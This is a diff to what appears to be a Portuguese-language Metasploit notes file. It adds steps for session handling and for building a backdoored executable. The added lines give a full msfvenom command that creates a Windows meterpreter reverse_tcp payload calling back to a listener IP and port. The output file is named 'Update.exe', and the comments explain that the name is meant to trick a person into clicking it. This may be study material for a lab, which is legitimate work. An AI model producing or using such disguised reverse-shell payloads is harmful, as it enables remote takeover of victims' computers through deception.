@@ -46,7 +46,13 @@ exploit  #inicia o ataque de brute force, necessário que o caminho da pasta e a
 [*] Auxiliary module execution completed
 
 sessions # comando para verificar as sessões
-sessions 1 # comando para iniciar a interação com o host
+sessions 1 # comando para iniciar a interação com o host, ctrl c para deslogar e exit para sair do msfconsole
 
+# Adicionar um backdoor em um executável
+# será necessário saber o Ip que esta rodando o kali e o Ip que receberá o ataque, será usado o módulo venom para
+# criar um executável malicioso.
+msfvenom -p windows/meterpreter/reverse_tcp -a x86 --platform windows LHOST=192.168.0.106 LPORT=4444 -f exe -o Update.exe
+# comando que cria o executavel com o nome Update.exe, o nome pode ser outro com a finaliade de enaganar a pessoa e ela clicar
+#para a plataforma windows x86 de um ls para validar
 
 
